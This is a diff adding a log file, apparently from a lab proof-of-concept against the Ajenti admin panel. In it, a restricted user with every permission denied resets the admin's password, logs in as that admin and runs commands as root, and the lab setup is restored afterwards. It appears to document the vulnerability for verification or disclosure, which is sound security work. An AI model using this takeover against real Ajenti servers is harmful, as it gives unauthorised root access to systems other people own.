@@ -1,0 +1,68 @@
+--- root login: HTTP 200
+headers: {'X-Auth-Identity': '', 'Content-Type': 'application/json', 'X-Worker-Name': 'restricted session', 'Set-Cookie': 'session=<REDACTED_LAB_HEX_VALUE>; HttpOnly; Path=/'}
+body: {"success": true, "username": "root"}
+restricted permission map: all 49 set false
+--- create admin + restricted users: HTTP 200
+headers: {'X-Auth-Identity': 'root', 'Content-Type': 'application/json', 'X-Worker-Name': 'session 12'}
+body: {"users": {"ajentiadmin": {"email": "admin@lab.local", "permissions": {}, "uid": 0}, "ajentirestricted": {"email": "restricted@lab.local", "permissions": {"check_cert:check": false, "core:config:read": false, "core:config:write": false, "crontab:read": false, "crontab:write": false, "datetime:write"
+--- set admin password: HTTP 200
+headers: {'X-Auth-Identity': 'root', 'Content-Type': 'application/json', 'X-Worker-Name': 'session 12'}
+body: null
+--- set restricted password: HTTP 200
+headers: {'X-Auth-Identity': 'root', 'Content-Type': 'application/json', 'X-Worker-Name': 'session 12'}
+body: null
+--- switch provider to users: HTTP 200
+headers: {'X-Auth-Identity': 'root', 'Content-Type': 'application/json', 'X-Worker-Name': 'session 12'}
+body: {"auth": {"allow_sudo": true, "emails": {}, "provider": "users", "users_file": "/etc/ajenti/users.yml"}, "bind": {"host": "0.0.0.0", "mode": "tcp", "port": 8000}, "color": "default", "email": {"enable": false, "templates": {}}, "language": "en", "logo": "/opt/ajenti/lib/python3.12/site-packages/aj/s
+--- restricted login: HTTP 200
+headers: {'X-Auth-Identity': '', 'Content-Type': 'application/json', 'X-Worker-Name': 'restricted session', 'Set-Cookie': 'session=<REDACTED_LAB_HEX_VALUE>; HttpOnly; Path=/'}
+body: {"success": true, "username": "ajentirestricted"}
+--- restricted identity: HTTP 200
+headers: {'X-Auth-Identity': 'ajentirestricted', 'Content-Type': 'application/json', 'X-Worker-Name': 'session 13'}
+body: {"identity": {"user": "ajentirestricted", "uid": 0, "effective": 0, "elevation_allowed": true, "profile": {"email": "restricted@lab.local", "permissions": {"check_cert:check": false, "core:config:read": false, "core:config:write": false, "crontab:read": false, "crontab:write": false, "datetime:write": false, "dns_api:read": false, "dns_api:write": false, "docker:read": false, "docker:write": false, "filesystem:read": false, "filesystem:write": false, "fstab:mount:read": false, "fstab:mount:umoun
+--- denied auth-users/config read: HTTP 403
+headers: {'X-Auth-Identity': 'ajentirestricted', 'Content-Type': 'application/json', 'X-Worker-Name': 'session 13'}
+body: "Forbidden"
+--- denied core/config read: HTTP 403
+headers: {'X-Auth-Identity': 'ajentirestricted', 'Content-Type': 'application/json', 'X-Worker-Name': 'session 13'}
+body: "Forbidden"
+--- denied terminal/script: HTTP 403
+headers: {'X-Auth-Identity': 'ajentirestricted', 'X-Worker-Name': 'session 13'}
+body: Forbidden: permission "terminal:scripts" is required
+--- denied terminal/create: HTTP 403
+headers: {'X-Auth-Identity': 'ajentirestricted', 'X-Worker-Name': 'session 13'}
+body: Forbidden: permission "terminal:open" is required
+--- denied services/do: HTTP 403
+headers: {'X-Auth-Identity': 'ajentirestricted', 'X-Worker-Name': 'session 13'}
+body: Forbidden: permission "services:manage" is required
+--- denied filesystem/write: HTTP 403
+headers: {'X-Auth-Identity': 'ajentirestricted', 'X-Worker-Name': 'session 13'}
+body: Forbidden: permission "filesystem:write" is required
+--- baseline admin login: HTTP 200
+headers: {'X-Auth-Identity': '', 'Content-Type': 'application/json', 'X-Worker-Name': 'restricted session', 'Set-Cookie': 'session=<REDACTED_LAB_HEX_VALUE>; HttpOnly; Path=/'}
+body: {"success": true, "username": "ajentiadmin"}
+--- EXPLOIT set admin password: HTTP 200
+headers: {'X-Auth-Identity': 'ajentirestricted', 'Content-Type': 'application/json', 'X-Worker-Name': 'session 13'}
+body: null
+--- login as taken-over admin attempt 1: HTTP 200
+headers: {'X-Auth-Identity': '', 'Content-Type': 'application/json', 'X-Worker-Name': 'restricted session'}
+body: {"success": false, "error": null}
+--- login as taken-over admin attempt 2: HTTP 200
+headers: {'X-Auth-Identity': '', 'Content-Type': 'application/json', 'X-Worker-Name': 'restricted session', 'Set-Cookie': 'session=<REDACTED_LAB_HEX_VALUE>; HttpOnly; Path=/'}
+body: {"success": true, "username": "ajentiadmin"}
+--- login with old admin password (must fail): HTTP 200
+headers: {'X-Auth-Identity': '', 'Content-Type': 'application/json', 'X-Worker-Name': 'restricted session'}
+body: {"success": false, "error": null}
+--- admin identity: HTTP 200
+headers: {'X-Auth-Identity': 'ajentiadmin', 'Content-Type': 'application/json', 'X-Worker-Name': 'session 15'}
+body: {"identity": {"user": "ajentiadmin", "uid": 0, "effective": 0, "elevation_allowed": true, "profile": {"email": "admin@lab.local", "permissions": {}, "uid": 0}}, "machine": {"name": "ajenti-lab", "hostname": "ajenti-lab"}, "color": "default"}
+--- admin root command execution: HTTP 200
+headers: {'X-Auth-Identity': 'ajentiadmin', 'Content-Type': 'application/json', 'X-Worker-Name': 'session 15'}
+body: {"code": 0, "output": "uid=0(root) gid=0(root) groups=0(root)\najenti-lab\nAUTH_USERS_PASSWORD_TAKEOVER\n", "stderr": ""}
+ADMIN SCRIPT OUTPUT: {"code": 0, "output": "uid=0(root) gid=0(root) groups=0(root)\najenti-lab\nAUTH_USERS_PASSWORD_TAKEOVER\n", "stderr": ""}
+--- restore users.yml: HTTP 200
+headers: {'X-Auth-Identity': 'root', 'Content-Type': 'application/json', 'X-Worker-Name': 'session 12'}
+body: {"users": {}}
+--- restore provider: HTTP 200
+headers: {'X-Auth-Identity': 'root', 'Content-Type': 'application/json', 'X-Worker-Name': 'session 12'}
+body: {"auth": {"allow_sudo": true, "emails": {}, "provider": "os", "users_file": "/etc/ajenti/users.yml"}, "bind": {"host": "0.0.0.0", "mode": "tcp", "port": 8000}, "color": "default", "email": {"enable": false, "templates": {}}, "language": "en", "logo": "/opt/ajenti/lib/python3.12/site-packages/aj/stat
